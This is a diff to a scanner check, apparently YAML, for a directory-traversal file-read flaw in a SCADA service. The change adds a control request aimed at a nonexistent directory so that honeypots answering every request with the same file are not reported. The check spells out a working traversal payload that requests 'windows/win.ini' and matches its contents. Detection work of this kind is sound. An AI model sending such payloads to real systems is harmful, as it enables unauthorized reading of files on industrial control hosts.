@@ -70,9 +70,14 @@ steps:
     action: script
     store_as: rf
     code: |
-      let req = "RF%SCADAPRO\\..\\..\\..\\..\\..\\..\\" + file
-        + "\t256\t-1\t0\t268435456\t3\t0\t4\t0\t0";
-      hexstr(req) + "00"
+      let tail = "\t256\t-1\t0\t268435456\t3\t0\t4\t0\t0";
+      let base = "RF%SCADAPRO\\..\\..\\..\\..\\..\\..\\";
+      // The control asks for the same file behind a directory that does not
+      // exist: a server that serves the file for every name answers it too.
+      #{
+        probe: hexstr(base + file + tail) + "00",
+        control: hexstr(base + "noctis-absent-" + substr(oob_token, 0, 8) + "\\" + file + tail) + "00"
+      }
     loop:
       over:
         - "windows/win.ini"
@@ -86,15 +91,52 @@ steps:
     action: tcp_dialogue
     port: "{{port}}"
     read_banner: true
-    send_hex: "{{rf}}"
+    send_hex: "{{rf.probe}}"
     # Runs on unknown ports: a service that never greets costs the whole
     # first-byte wait (timeout_secs), so keep it short.
     timeout_secs: 3
     store_as: r
 
+  - id: probe-hit
+    action: script
+    store_as: ph
+    code: |
+      let t = if type_of(r.transcript) == "string" { r.transcript } else { "" };
+      r.connected == true && ereg("(?i)(\\[boot loader\\]|; for 16-bit app support|\\[fonts\\][\\s\\S]*\\[extensions\\])", t)
+
+  # Absent-file control: same request shape, file behind a missing directory.
+  # A server that answers every request with the same file text (honeypot,
+  # tarpit) returns the signature here too and is not reported. It runs only
+  # after a hit and waits longer for its reply than the probe did, so a slow
+  # blanket responder cannot answer the probe but miss the control.
+  - id: init-control
+    action: set_var
+    var_name: rc
+    var_value: {connected: false, transcript: ""}
+
+  - id: absent-file-control
+    action: tcp_dialogue
+    port: "{{port}}"
+    condition: "ph == true"
+    read_banner: true
+    send_hex: "{{rf.control}}"
+    timeout_secs: 8
+    store_as: rc
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let sig = "(?i)(\\[boot loader\\]|; for 16-bit app support|\\[fonts\\][\\s\\S]*\\[extensions\\])";
+      let t = if type_of(r.transcript) == "string" { r.transcript } else { "" };
+      let tc = if type_of(rc.transcript) == "string" { rc.transcript } else { "" };
+      let hit = r.connected == true && ereg(sig, t);
+      let ctrl_ok = rc.connected == true && !ereg(sig, tc);
+      #{ report: hit && ctrl_ok }
+
   - id: file-content
     action: match
-    condition: "r.connected == true"
+    condition: "v.report == true"
     source: r.transcript
     pattern: "(?i)(\\[boot loader\\]|; for 16-bit app support|\\[fonts\\][\\s\\S]*\\[extensions\\])"
     on_match:
